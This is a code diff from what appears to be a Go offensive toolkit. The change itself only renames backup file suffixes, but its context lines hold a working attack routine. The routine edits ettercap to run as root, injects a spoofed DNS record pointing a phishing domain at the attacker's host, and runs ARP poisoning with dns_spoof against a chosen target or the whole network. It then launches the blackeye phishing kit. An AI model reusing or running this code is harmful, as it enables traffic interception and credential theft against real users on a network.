@@ -517,9 +517,9 @@ func CyberPhish() {
 func NinjaEttercap(LHost, GateWay, PhFakeDns, RHost, IFace, Target string) {
     switch strings.ToLower(Target) {
     case "one":
-        filePathO := "/etc/ettercap/etter.conf.bak_africana"
+        filePathO := "/etc/ettercap/etter.conf.bak_afr"
         if _, err := os.Stat(filePathO); os.IsNotExist(err) {
-            subprocess.Run(`cp -rf /etc/ettercap/etter.conf /etc/ettercap/etter.conf.bak_africana`)
+            subprocess.Run(`cp -rf /etc/ettercap/etter.conf /etc/ettercap/etter.conf.bak_afr`)
             filesToReplacements := map[string]map[string]string{
                 "/etc/ettercap/etter.conf": {
                     `ec_uid = 65534`: `ec_uid = 0`,
@@ -532,9 +532,9 @@ func NinjaEttercap(LHost, GateWay, PhFakeDns, RHost, IFace, Target string) {
             }
         utils.Editors(filesToReplacements)
         }
-        filePathT := "/etc/ettercap/etter.dns.bak_africana"
+        filePathT := "/etc/ettercap/etter.dns.bak_afr"
         if _, err := os.Stat(filePathT); os.IsNotExist(err) {
-            subprocess.Run(`cp -rf /etc/ettercap/etter.dns /etc/ettercap/etter.dns.bak_africana`)
+            subprocess.Run(`cp -rf /etc/ettercap/etter.dns /etc/ettercap/etter.dns.bak_afr`)
             newString  := fmt.Sprintf("# vim:ts=8:noexpandtab\n%s%s%s", utils.PhFakeDns, " A ", utils.LHost)
             filesToReplacements := map[string]map[string]string{
                 "/etc/ettercap/etter.dns": {
@@ -546,13 +546,13 @@ func NinjaEttercap(LHost, GateWay, PhFakeDns, RHost, IFace, Target string) {
         subprocess.Run(`xterm -geometry 128x33 -T 'Glory be To Lord God Jesus Christ' -e "ettercap -TQi %s -M arp:remote -P dns_spoof /%s// /%s//" &`, IFace, utils.RHost, GateWay)
         subprocess.Run(`cd %s/blackeye; bash ./blackeye.sh`, utils.PhishersTools)
         fmt.Printf("%s", "\n")
-        subprocess.Run(`rm -rf /etc/ettercap/etter.conf; rm -rf /etc/ettercap/etter.dns; mv /etc/ettercap/etter.conf.bak_africana /etc/ettercap/etter.conf; mv /etc/ettercap/etter.dns.bak_africana /etc/ettercap/etter.dns`)
+        subprocess.Run(`rm -rf /etc/ettercap/etter.conf; rm -rf /etc/ettercap/etter.dns; mv /etc/ettercap/etter.conf.bak_afr /etc/ettercap/etter.conf; mv /etc/ettercap/etter.dns.bak_afr /etc/ettercap/etter.dns`)
         return
 
     case "all":
-        filePathO := "/etc/ettercap/etter.conf.bak_africana"
+        filePathO := "/etc/ettercap/etter.conf.bak_afr"
         if _, err := os.Stat(filePathO); os.IsNotExist(err) {
-            subprocess.Run(`cp -rf /etc/ettercap/etter.conf /etc/ettercap/etter.conf.bak_africana`)
+            subprocess.Run(`cp -rf /etc/ettercap/etter.conf /etc/ettercap/etter.conf.bak_afr`)
             filesToReplacements := map[string]map[string]string{
                 "/etc/ettercap/etter.conf": {
                     `ec_uid = 65534`: `ec_uid = 0`,
@@ -566,9 +566,9 @@ func NinjaEttercap(LHost, GateWay, PhFakeDns, RHost, IFace, Target string) {
         utils.Editors(filesToReplacements)
         }
 
-        filePathT := "/etc/ettercap/etter.dns.bak_africana"
+        filePathT := "/etc/ettercap/etter.dns.bak_afr"
         if _, err := os.Stat(filePathT); os.IsNotExist(err) {
-            subprocess.Run(`cp -rf /etc/ettercap/etter.dns /etc/ettercap/etter.dns.bak_africana`)
+            subprocess.Run(`cp -rf /etc/ettercap/etter.dns /etc/ettercap/etter.dns.bak_afr`)
             newString  := fmt.Sprintf("# vim:ts=8:noexpandtab\n%s%s%s", utils.PhFakeDns, " A ", utils.LHost)
             filesToReplacements := map[string]map[string]string{
                 "/etc/ettercap/etter.dns": {
@@ -582,7 +582,7 @@ func NinjaEttercap(LHost, GateWay, PhFakeDns, RHost, IFace, Target string) {
         subprocess.Run(`xterm -geometry 128x33 -T 'Glory be To Lord God Jesus Christ' -e "ettercap -TQi %s -M arp:remote -P dns_spoof ///" &`, IFace)
         subprocess.Run(`cd %s/blackeye; bash ./blackeye.sh`, utils.PhishersTools)
         fmt.Printf("%s", "\n")
-        subprocess.Run(`rm -rf /etc/ettercap/etter.conf; rm -rf /etc/ettercap/etter.dns; mv /etc/ettercap/etter.conf.bak_africana /etc/ettercap/etter.conf; mv /etc/ettercap/etter.dns.bak_africana /etc/ettercap/etter.dns`)
+        subprocess.Run(`rm -rf /etc/ettercap/etter.conf; rm -rf /etc/ettercap/etter.dns; mv /etc/ettercap/etter.conf.bak_afr /etc/ettercap/etter.conf; mv /etc/ettercap/etter.dns.bak_afr /etc/ettercap/etter.dns`)
         return
 
     default:
